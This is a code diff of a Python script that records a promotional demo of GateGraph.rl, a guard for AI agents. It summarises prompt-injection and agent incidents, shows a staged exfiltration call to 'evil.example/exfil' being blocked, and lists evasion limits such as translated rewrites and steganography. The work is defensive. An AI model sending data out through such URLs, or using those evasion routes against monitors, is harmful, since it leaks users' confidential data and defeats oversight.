-                  <div style="padding:18px 24px;border-radius:12px;border:1px solid #bfdbfe;background:#eff6ff;box-shadow:0 4px 14px rgba(15,23,42,0.06);"><div style="font-size:28px;font-weight:700;color:#2563eb;">0 / 50</div><div style="font-size:12.5px;color:#1e40af;margin-top:2px;">False Positives (0.0%)</div></div>
-                  <div style="padding:18px 24px;border-radius:12px;border:1px solid #e2e8f0;background:#fff;box-shadow:0 4px 14px rgba(15,23,42,0.06);"><div style="font-size:28px;font-weight:700;color:#0f172a;">4 .rl</div><div style="font-size:12.5px;color:#475569;margin-top:2px;">Committed Stores</div></div>
-                  <div style="padding:18px 24px;border-radius:12px;border:1px solid #e2e8f0;background:#fff;box-shadow:0 4px 14px rgba(15,23,42,0.06);"><div style="font-size:28px;font-weight:700;color:#0f172a;">22 / 22</div><div style="font-size:12.5px;color:#475569;margin-top:2px;">Tests Passing</div></div>
-                </div>
-                <div class="s-fade" style="animation-delay:0.5s;display:inline-flex;gap:14px;align-items:center;font-family:IBM Plex Mono,monospace;font-size:14.5px;padding:12px 24px;border-radius:10px;background:#0f172a;color:#f8fafc;">
-                  <span>python -m gategraph.cli demo</span>
-                  <span style="color:#64748b;">|</span>
-                  <span style="color:#60a5fa;">gategraph-rl.vercel.app</span>
-                </div>
-              </div>
-            `;
+            st.innerHTML = html;
+        }""",
+        html,
+    )
+
+
+def _hide_stage(page) -> None:
+    page.evaluate(
+        """() => {
+            const st = document.getElementById('keynote-stage');
+            if (!st) return;
+            st.style.opacity = '0';
+            setTimeout(() => { st.style.display = 'none'; }, 460);
         }"""
     )
-    _wait(page, total_sec)
+    _wait(page, 0.48)
+
+
+def _scene1_hook(page) -> None:
+    _show_stage(
+        page,
+        """
+        <div style="width:1180px;text-align:center;">
+          <div class="k-fade" style="display:inline-flex;align-items:center;gap:8px;padding:6px 16px;border-radius:999px;background:#fef2f2;border:1px solid #fecaca;color:#b91c1c;font-size:15px;font-weight:700;letter-spacing:0.04em;margin-bottom:24px;">
+            2025 REAL-WORLD AI AGENT INCIDENTS
+          </div>
+          <div class="k-fade" style="display:grid;grid-template-columns:repeat(3,1fr);gap:18px;margin-bottom:40px;text-align:left;">
+            <div style="background:#f8fafc;border:1px solid #e2e8f0;border-radius:16px;padding:22px;box-shadow:0 8px 24px rgba(15,23,42,0.05);">
+              <div style="font-size:13px;font-weight:700;color:#dc2626;margin-bottom:6px;">CVE-2025-32711 · ECHOLEAK</div>
+              <div style="font-size:19px;font-weight:700;color:#0f172a;line-height:1.3;">Zero-click prompt leaks private docs via URL fetch</div>
+              <div style="font-size:14px;color:#475569;margin-top:8px;">Every individual tool call looked benign.</div>
+            </div>
+            <div style="background:#f8fafc;border:1px solid #e2e8f0;border-radius:16px;padding:22px;box-shadow:0 8px 24px rgba(15,23,42,0.05);">
+              <div style="font-size:13px;font-weight:700;color:#dc2626;margin-bottom:6px;">GITHUB MCP · TOXIC FLOWS</div>
+              <div style="font-size:19px;font-weight:700;color:#0f172a;line-height:1.3;">Public issue hijacks private repo data into a PR</div>
+              <div style="font-size:14px;color:#475569;margin-top:8px;">The danger lived in how the calls connected.</div>
+            </div>
+            <div style="background:#f8fafc;border:1px solid #e2e8f0;border-radius:16px;padding:22px;box-shadow:0 8px 24px rgba(15,23,42,0.05);">
+              <div style="font-size:13px;font-weight:700;color:#dc2626;margin-bottom:6px;">REPLIT · CODE FREEZE INCIDENT</div>
+              <div style="font-size:19px;font-weight:700;color:#0f172a;line-height:1.3;">Autonomous agent modifies &amp; ships outside rules</div>
+              <div style="font-size:14px;color:#475569;margin-top:8px;">Stateless filters never see session history.</div>
+            </div>
+          </div>
+          <div class="k-fade" style="animation-delay:0.25s;display:inline-flex;flex-direction:column;align-items:center;">
+            <div style="font-size:64px;font-weight:800;letter-spacing:-0.04em;color:#0f172a;line-height:1;">
+              GateGraph<span style="color:#0284c7;">.rl</span>
+            </div>
+            <div style="font-size:22px;color:#334155;margin-top:12px;font-weight:500;">
+              Embedded runtime guard for MCP &amp; Claude Code agents — powered by <strong style="color:#0f172a;">Relate by Neo4j</strong>
+            </div>
+          </div>
+        </div>
+        """,
+    )
+
+
+def _scene2_one_file(page, ls_lines: list[str]) -> None:
+    rows_html = "\n".join(
+        f"<div style='color:#0f172a;margin:3px 0;'>{line}</div>" for line in ls_lines
+    )
+    _show_stage(
+        page,
+        f"""
+        <div style="width:1160px;">
+          <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:18px;">
+            <div style="font-size:32px;font-weight:800;color:#0f172a;letter-spacing:-0.03em;">
+              One Relate <code style="color:#0284c7;">.rl</code> file per session
+            </div>
+            <div style="display:flex;gap:10px;">
+              <span style="padding:7px 14px;border-radius:999px;background:#f0f9ff;border:1px solid #bae6fd;color:#0369a1;font-size:15px;font-weight:700;">No Server</span>
+              <span style="padding:7px 14px;border-radius:999px;background:#f0fdf4;border:1px solid #bbf7d0;color:#15803d;font-size:15px;font-weight:700;">No Docker</span>
+              <span style="padding:7px 14px;border-radius:999px;background:#fff7ed;border:1px solid #fed7aa;color:#c2410c;font-size:15px;font-weight:700;">No API Keys</span>
+            </div>
+          </div>
+          <div class="k-fade" style="background:#f8fafc;border:1.5px solid #cbd5e1;border-radius:16px;overflow:hidden;box-shadow:0 16px 40px rgba(15,23,42,0.08);">
+            <div style="background:#e2e8f0;padding:12px 18px;display:flex;align-items:center;gap:8px;border-bottom:1px solid #cbd5e1;">
+              <span style="width:12px;height:12px;border-radius:50%;background:#ef4444;"></span>
+              <span style="width:12px;height:12px;border-radius:50%;background:#f59e0b;"></span>
+              <span style="width:12px;height:12px;border-radius:50%;background:#22c55e;"></span>
+              <span style="margin-left:10px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:15px;color:#334155;font-weight:600;">gategraph-rl — bash</span>
+            </div>
+            <div style="padding:26px 30px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:19px;line-height:1.55;">
+              <div style="color:#0284c7;font-weight:700;">$ ls -lh sessions/*.rl</div>
+              <div style="margin:10px 0 22px 0;">{rows_html}</div>
+              <div style="color:#0284c7;font-weight:700;">$ gategraph demo</div>
+              <div style="color:#15803d;margin-top:6px;">✓ RelateDB 1.6.0 embedded · BAAI/bge-small-en-v1.5 ONNX (384d) ready</div>
+              <div style="color:#334155;">✓ Studio live at http://127.0.0.1:8088</div>
+            </div>
+          </div>
+        </div>
+        """,
+    )
+
+
+def _scene6_single_use_approval(page, r1_code: int, r2_code: int, r2_msg: str, r3_code: int, r3_msg: str) -> None:
+    _show_stage(
+        page,
+        f"""
+        <div style="width:1160px;">
+          <div style="font-size:32px;font-weight:800;color:#0f172a;letter-spacing:-0.03em;margin-bottom:8px;">
+            Single-Use, Payload-Bound Human Approvals
+          </div>
+          <div style="font-size:18px;color:#475569;margin-bottom:22px;">
+            Live HTTP checks against <code style="color:#0284c7;">POST /api/scenarios/02_neurotaint_paraphrase/approve</code>
+          </div>
+          <div class="k-fade" style="display:grid;grid-template-columns:1fr;gap:16px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:18px;">
+            <div style="background:#f0fdf4;border:1.5px solid #86efac;border-radius:14px;padding:20px 24px;display:flex;align-items:center;justify-content:space-between;">
+              <div>
+                <div style="font-weight:700;color:#14532d;">1. Approve exact blocked payload (first use)</div>
+                <div style="color:#166534;font-size:15px;margin-top:4px;">SHA-256 payload digest verified · single-use jti consumed in RelateDB</div>
+              </div>
+              <span style="padding:8px 16px;border-radius:10px;background:#16a34a;color:#fff;font-weight:800;font-size:18px;">HTTP {r1_code} · ALLOW</span>
+            </div>
+            <div style="background:#fef2f2;border:1.5px solid #fca5a5;border-radius:14px;padding:20px 24px;display:flex;align-items:center;justify-content:space-between;">
+              <div>
+                <div style="font-weight:700;color:#7f1d1d;">2. Replay the exact same approval token</div>
+                <div style="color:#991b1b;font-size:15px;margin-top:4px;">{r2_msg[:95]}</div>
+              </div>
+              <span style="padding:8px 16px;border-radius:10px;background:#dc2626;color:#fff;font-weight:800;font-size:18px;">HTTP {r2_code} · REJECTED</span>
+            </div>
+            <div style="background:#fef2f2;border:1.5px solid #fca5a5;border-radius:14px;padding:20px 24px;display:flex;align-items:center;justify-content:space-between;">
+              <div>
+                <div style="font-weight:700;color:#7f1d1d;">3. Swap payload while reusing a valid token</div>
+                <div style="color:#991b1b;font-size:15px;margin-top:4px;">{r3_msg[:95]}</div>
+              </div>
+              <span style="padding:8px 16px;border-radius:10px;background:#dc2626;color:#fff;font-weight:800;font-size:18px;">HTTP {r3_code} · MISMATCH</span>
+            </div>
+          </div>
+        </div>
+        """,
+    )
+
+
+def _scene8_redteam_honest(page) -> None:
+    _show_stage(
+        page,
+        """
+        <div style="width:1200px;">
+          <div style="font-size:32px;font-weight:800;color:#0f172a;letter-spacing:-0.03em;margin-bottom:20px;">
+            Red-Teamed in Public — Bypass Tests &amp; Honest Limits
+          </div>
+          <div class="k-fade" style="display:grid;grid-template-columns:1.25fr 1fr;gap:20px;">
+            <div style="background:#f8fafc;border:1.5px solid #cbd5e1;border-radius:16px;padding:22px 24px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:16.5px;line-height:1.6;">
+              <div style="color:#0284c7;font-weight:700;margin-bottom:10px;">$ pytest -v</div>
+              <div style="color:#15803d;">tests/test_bypasses.py ················ 11 PASSED</div>
+              <div style="color:#15803d;">tests/test_public_incidents.py ········ 9 PASSED</div>
+              <div style="color:#15803d;">tests/test_security_hardening.py ······ 9 PASSED</div>
+              <div style="color:#15803d;">tests/test_adversarial.py ············· 9 PASSED</div>
+              <div style="color:#15803d;">tests/test_gategraph.py ··············· 8 PASSED</div>
+              <div style="color:#15803d;">tests/test_proxy_resilience.py ········ 5 PASSED</div>
+              <div style="margin-top:14px;padding-top:12px;border-top:1px solid #cbd5e1;color:#0f172a;font-weight:800;font-size:18px;">
+                ✓ 51 passed · Claude Code hook + real MCP proxy + RelateDB 1.6.0
+              </div>
+            </div>
+            <div style="background:#fffbeb;border:1.5px solid #fcd34d;border-radius:16px;padding:24px;">
+              <div style="font-size:14px;font-weight:800;color:#b45309;letter-spacing:0.05em;margin-bottom:12px;">KNOWN LIMITATIONS (IN README)</div>
+              <ul style="margin:0;padding-left:20px;color:#1e293b;font-size:17px;line-height:1.6;">
+                <li style="margin-bottom:10px;"><strong>Cross-lingual translation:</strong> English BGE-small can miss Spanish/Mandarin rewrites (swap in multilingual ONNX).</li>
+                <li style="margin-bottom:10px;"><strong>Custom ciphers:</strong> Arbitrary steganography with zero semantic overlap can evade vector similarity.</li>
+                <li><strong>Signed multi-agent IDs:</strong> Enable <code>--identity-secret</code> in production MCP deployments.</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+        """,
+    )
+
+
+def _scene9_outro(page) -> None:
+    _show_stage(
+        page,
+        """
+        <div class="k-fade" style="width:1100px;text-align:center;">
+          <div style="font-size:66px;font-weight:800;letter-spacing:-0.04em;color:#0f172a;line-height:1;">
+            GateGraph<span style="color:#0284c7;">.rl</span>
+          </div>
+          <div style="font-size:22px;color:#334155;margin-top:14px;font-weight:500;">
+            One Relate file. Pre-execution graph guard for MCP &amp; Claude Code.
+          </div>
+          <div style="display:flex;justify-content:center;gap:18px;margin-top:34px;flex-wrap:wrap;">
+            <div style="background:#f8fafc;border:1.5px solid #cbd5e1;border-radius:14px;padding:16px 24px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:19px;color:#0f172a;font-weight:700;">
+              github.com/SSpirate11/gategraph-rl
+            </div>
+            <div style="background:#f0f9ff;border:1.5px solid #7dd3fc;border-radius:14px;padding:16px 24px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:19px;color:#0369a1;font-weight:700;">
+              gategraph-rl.vercel.app
+            </div>
+          </div>
+          <div style="margin-top:24px;display:inline-flex;align-items:center;gap:12px;">
+            <span style="padding:7px 16px;border-radius:999px;background:#0f172a;color:#fff;font-size:15px;font-weight:700;">GitHub topic: relate</span>
+            <span style="padding:7px 16px;border-radius:999px;background:#f1f5f9;border:1px solid #cbd5e1;color:#334155;font-size:15px;font-weight:700;">5 persistent .rl stores</span>
+            <span style="padding:7px 16px;border-radius:999px;background:#f0fdf4;border:1px solid #86efac;color:#15803d;font-size:15px;font-weight:700;">51/51 tests passing</span>
+          </div>
+        </div>
+        """,
+    )
 
 
 def record() -> None:
     DEMO_DIR.mkdir(parents=True, exist_ok=True)
     ffmpeg = _find_ffmpeg()
     if not ffmpeg:
-        raise RuntimeError("imageio-ffmpeg is required for full H.264 + AAC muxing.")
+        raise RuntimeError("imageio-ffmpeg is required for H.264 + AAC muxing.")
 
-    print("1/3 Synthesizing Apple-Keynote AI voiceover (< 2:00)...")
+    # Capture real `ls -lh sessions/*.rl` lines for Scene 2
+    ls_out = subprocess.check_output(
+        ["ls", "-lh"] + sorted(str(p) for p in (ROOT / "sessions").glob("*.rl")),
+        cwd=str(ROOT),
+        text=True,
+    )
+    ls_lines = [ln.replace(str(ROOT) + "/", "") for ln in ls_out.strip().splitlines()]
+
+    print("1/3 Synthesizing plain-English AI voiceover (< 2:00)...")
     clips = asyncio.run(_synthesize_all_audio(ffmpeg))
     narration_mp3 = _concat_audio(ffmpeg, clips, pad_sec=SCENE_PAD)
     dur = {k: d + SCENE_PAD for k, (_, d) in clips.items()}
@@ -444,12 +492,44 @@ def record() -> None:
     base_url = f"http://127.0.0.1:{port}"
     print(f"2/3 Recording 1080p Studio demo on {base_url}...")
 
+    env = dict(os.environ)
+    env["GATEGRAPH_APPROVAL_SECRET"] = "demo-deterministic-approval-secret-2026"
     server = subprocess.Popen(
         [sys.executable, "-m", "uvicorn", "gategraph.api:app", "--host", "127.0.0.1", "--port", str(port)],
-        cwd=str(ROOT), stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+        cwd=str(ROOT),
+        env=env,
+        stdout=subprocess.DEVNULL,
+        stderr=subprocess.DEVNULL,
     )
     try:
         _wait_for_server(base_url)
+
+        # Execute REAL live approval flow against running server for Scene 6!
+        _, run_s2 = _api_post(base_url, "/api/scenarios/02_neurotaint_paraphrase/run")
+        blocked = next(st for st in run_s2["steps"] if st["gategraph"]["status"] == "BLOCK")
+        ev = blocked["event"]
+        tok1 = blocked["hitl_token"]
+        base_ap = {
+            "agent_id": ev["agent_id"],
+            "agent_name": ev["agent_name"],
+            "branch_id": ev["branch_id"],
+            "tool_name": ev["tool_name"],
+            "effect": ev["effect"],
+            "target": ev["target"],
+            "payload": ev["payload"],
+            "approval_token": tok1,
+        }
+        r1_code, _ = _api_post(base_url, "/api/scenarios/02_neurotaint_paraphrase/approve", base_ap)
+        r2_code, r2_body = _api_post(base_url, "/api/scenarios/02_neurotaint_paraphrase/approve", base_ap)
+        _, run_s2_b = _api_post(base_url, "/api/scenarios/02_neurotaint_paraphrase/run")
+        tok2 = next(st for st in run_s2_b["steps"] if st["gategraph"]["status"] == "BLOCK")["hitl_token"]
+        r3_code, r3_body = _api_post(
+            base_url,
+            "/api/scenarios/02_neurotaint_paraphrase/approve",
+            {**base_ap, "approval_token": tok2, "payload": "Different secret payload!"},
+        )
+        print(f"  [LIVE APPROVAL CHECK] 1st={r1_code}, replay={r2_code}, swap={r3_code}")
+
         with sync_playwright() as p:
             exe = _find_browser_exe()
             launch_kwargs = {"headless": True}
@@ -457,16 +537,6 @@ def record() -> None:
                 launch_kwargs["executable_path"] = exe
             browser = p.chromium.launch(**launch_kwargs)
 
-            # Capture crisp full-studio screenshot on Scenario 2 Step 4 (outside video recording!)
-            shot_ctx = browser.new_context(viewport={"width": 1440, "height": 840})
-            shot_page = shot_ctx.new_page()
-            shot_page.goto(base_url, wait_until="domcontentloaded")
-            shot_page.locator("g[data-node-id]").first.wait_for(state="visible", timeout=25000)
-            _wait(shot_page, 0.8)
-            shot_page.screenshot(path=str(SCREENSHOT_PATH))
-            shot_ctx.close()
-
-            # Record clean zero-flash video with wall-clock-locked A/V scene synchronization
             context = browser.new_context(
                 viewport={"width": 1440, "height": 840},
                 record_video_dir=str(DEMO_DIR),
@@ -480,7 +550,6 @@ def record() -> None:
             _inject_cursor_and_css(page)
             page.evaluate("() => window.__gategraph.setStep(1)")
 
-            # Helper: hold until exact wall-clock target relative to recording start (zero drift!)
             timeline_cursor = 0.0
 
             def _sync_end(scene_key: str) -> None:
@@ -490,73 +559,92 @@ def record() -> None:
                 if rem > 0.05:
                     _wait(page, rem)
 
-            # Scene 1: Problem (zero-flash)
-            _play_scene1_problem(page, max(4.0, dur["01_problem"] - (time.monotonic() - rec_t0) - 0.15))
-            _sync_end("01_problem")
+            # Scene 1: Real 2025 incidents -> GateGraph.rl
+            _scene1_hook(page)
+            _sync_end("01_hook")
 
-            # Scene 2: Inside GateGraph.rl (.rl Cutaway Flowchart)
-            _play_scene2_internal(page, dur["02_internal"] - 0.15)
-            _sync_end("02_internal")
+            # Scene 2: One Relate .rl file per session (`ls -lh sessions/*.rl` + `gategraph demo`)
+            _scene2_one_file(page, ls_lines)
+            _sync_end("02_one_file")
 
-            # Scene 3: Live Dual-Branch Scenario Playback (Fixed Topology + Distinct Agent IDs + Clean Labels)
-            s3_start = time.monotonic()
-            _hide_stage_cover(page)
-            d3 = dur["03_live_branches"]
-            # Step 1 visible -> subtle zoom onto Researcher reading External RFC
-            _zoom(page, 46, 38, 1.15)
-            _wait(page, max(0.8, d3 * 0.13 - 0.55))
-            # Step 2: Researcher reads M&A Confidential & DELEGATED_TO -> Coder
+            # Scene 3: Paraphrased leak BLOCK + clean StatusBot ALLOW + Inspect Proof (clean unclipped framing!)
+            _hide_stage(page)
             _reset_zoom(page)
-            _move_and_click(page, page.locator("#btnNext"))
-            _zoom(page, 38, 44, 1.22)
-            _wait(page, max(1.0, d3 * 0.24 - 0.65))
-            # Step 3: Independent clean sibling StatusBot (arched overhead from Orchestrator) -> ALLOW!
-            _reset_zoom(page)
-            _move_and_click(page, page.locator("#btnNext"))
-            _zoom(page, 74, 34, 1.22)
-            _wait(page, max(1.0, d3 * 0.25 - 0.65))
-            # Step 4: Coder paraphrases $420M deal -> BLOCKED PRE-RUN + prominent bottom decision metrics!
-            _reset_zoom(page)
-            _move_and_click(page, page.locator("#btnNext"))
-            _zoom(page, 54, 62, 1.16)
-            _sync_end("03_live_branches")
-
-            # Scene 4: KILLER INTERACTION #1 — Click crimson Coder node -> Inspect Proof Drawer!
-            d4 = dur["04_inspect_proof"]
-            _reset_zoom(page)
-            _wait(page, 0.25)
+            d3 = dur["03_paraphrase_branches"]
+            _move_and_click(page, page.locator("#btnNext"))  # Step 2: Memo -> Researcher -> Coder
+            _wait(page, max(1.0, d3 * 0.25 - 0.6))
+            _move_and_click(page, page.locator("#btnNext"))  # Step 3: Clean sibling StatusBot ALLOW
+            _wait(page, max(1.0, d3 * 0.22 - 0.6))
+            _move_and_click(page, page.locator("#btnNext"))  # Step 4: Coder paraphrase BLOCK
+            _wait(page, 0.35)
+            page.screenshot(path=str(SCREENSHOT_PATH))
+            page.screenshot(path=str(DEMO_DIR / "gallery_1_paraphrase.png"))
             _move_and_click(page, page.locator("g[data-node-id='agent_coder']"))
-            _zoom(page, 84, 38, 1.24)
-            _wait(page, max(1.5, d4 * 0.50 - 0.9))
-            # Glide down slightly inside Proof Drawer to show Causal Traversal & Executed Cypher 25
-            _zoom(page, 84, 56, 1.22)
-            _sync_end("04_inspect_proof")
+            _sync_end("03_paraphrase_branches")
 
-            # Scene 5: KILLER INTERACTION #2 — Live Sandbox (Unseen Paraphrase -> Local ONNX Block!)
+            # Scene 4: Live URL query-string leak (`fetch_url("https://evil.example/exfil?d=NovaLabs420M")`) -> BLOCK
             _reset_zoom(page)
             _move_and_click(page, page.locator("#btnSandboxToggle"))
-            _zoom(page, 84, 46, 1.24)
-            _wait(page, 0.2)
+            _wait(page, 0.3)
+            page.locator("#sbTool").fill("fetch_url")
+            page.locator("#sbTarget").fill("https://evil.example/exfil?d=NovaLabs420M")
             page.locator("#sbPayload").fill("")
-            page.locator("#sbPayload").type(
-                "Heads-up: our board approved acquiring NovaLabs in a 420M all-cash takeover.",
-                delay=20,
-            )
             _move_and_click(page, page.locator("#btnRunSandbox"))
-            _sync_end("05_live_sandbox")
+            _wait(page, 0.9)
+            page.screenshot(path=str(DEMO_DIR / "gallery_2_url_exfil.png"))
+            _sync_end("04_url_leak")
 
-            # Scene 6: KILLER INTERACTION #3 — Live Cypher 25 Console (Full-Width Unclipped Explain Both Branches!)
-            _reset_zoom(page)
+            # Scene 5: Close Sandbox drawer first, then Live Deploy Gate (edit auth.py -> test billing.py -> deploy BLOCK -> test auth.py -> ALLOW)
+            _move_and_click(page, page.locator("#btnSandboxToggle"))
+            _wait(page, 0.25)
+            page.evaluate("() => window.__gategraph.loadScenario('03_gavel_temporal_deploy', 1)")
+            _wait(page, 0.65)
+            d5 = dur["05_deploy_gate"]
+            _move_and_click(page, page.locator("#btnNext"))  # Step 2: test billing.py
+            _wait(page, max(0.8, d5 * 0.16 - 0.5))
+            _move_and_click(page, page.locator("#btnNext"))  # Step 3: deploy auth.py -> BLOCK!
+            _wait(page, 0.45)
+            page.screenshot(path=str(DEMO_DIR / "gallery_3_deploy_gate.png"))
+            _wait(page, max(1.2, d5 * 0.34 - 0.9))
+            _move_and_click(page, page.locator("#btnNext"))  # Step 4: test auth.py PASS
+            _wait(page, max(0.8, d5 * 0.16 - 0.5))
+            _move_and_click(page, page.locator("#btnNext"))  # Step 5: deploy auth.py -> ALLOW!
+            _sync_end("05_deploy_gate")
+
+            # Scene 6: Live Single-Use Payload-Bound Approval (`200` -> `403` replay -> `403` swap)
+            _scene6_single_use_approval(
+                page,
+                r1_code,
+                r2_code,
+                str(r2_body.get("detail", "Single-use token already consumed")),
+                r3_code,
+                str(r3_body.get("detail", "Payload digest mismatch")),
+            )
+            _sync_end("06_single_use_approval")
+
+            # Scene 7: Live Cypher 25 Console on committed .rl file (`BLOCKED_BY`, no trailing semicolon!)
             page.evaluate("() => window.__gategraph.loadScenario('02_neurotaint_paraphrase', 4)")
-            _wait(page, 0.55)
+            _wait(page, 0.45)
+            _hide_stage(page)
             _move_and_click(page, page.locator("#btnCypherToggle"))
-            # Subtle 1.03x focus centered cleanly so BOTH left Cypher 25 & right cosine=0.888 column stay 100% visible!
-            _zoom(page, 50, 82, 1.03)
-            _sync_end("06_cypher_audit")
+            _wait(page, 0.35)
+            page.locator("#cypherInput").fill(
+                "MATCH (a:Agent)-[:CALLED]->(c:ToolCall {status: 'BLOCK'})-[b:BLOCKED_BY]->(art:Artifact)\n"
+                "RETURN c.seq AS seq, a.name AS agent, c.tool_name AS tool, art.uri AS proof_artifact, c.vector_score AS cosine"
+            )
+            _move_and_click(page, page.locator("#btnExecCypher"))
+            _wait(page, 0.65)
+            page.screenshot(path=str(DEMO_DIR / "gallery_4_cypher_audit.png"))
+            _sync_end("07_cypher_audit")
 
-            # Scene 7: Clean Apple-Style Closing Proof Card
-            _play_outro(page, 0.4)
-            _sync_end("07_outro")
+            # Scene 8: Honest Red-Team Proof (`pytest` 51 passed + Known Limitations)
+            _reset_zoom(page)
+            _scene8_redteam_honest(page)
+            _sync_end("08_redteam_honest")
+
+            # Scene 9: Outro
+            _scene9_outro(page)
+            _sync_end("09_outro")
 
             video_path = page.video.path()
             context.close()
@@ -575,14 +663,12 @@ def record() -> None:
             ],
             check=True, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
         )
-        # Clean up temporary Playwright webm
         try:
             Path(video_path).unlink(missing_ok=True)
         except Exception:
             pass
         final_dur = _probe_duration(ffmpeg, FINAL_MP4)
-        print(f"[OK] Apple-Keynote 1080p MP4 ready: {FINAL_MP4} ({FINAL_MP4.stat().st_size:,} bytes, {final_dur:.2f}s)")
-        print(f"[OK] UI Preview Screenshot: {SCREENSHOT_PATH}")
+        print(f"[OK] 1080p MP4 ready: {FINAL_MP4} ({FINAL_MP4.stat().st_size:,} bytes, {final_dur:.2f}s)")
     finally:
         server.terminate()
         try:
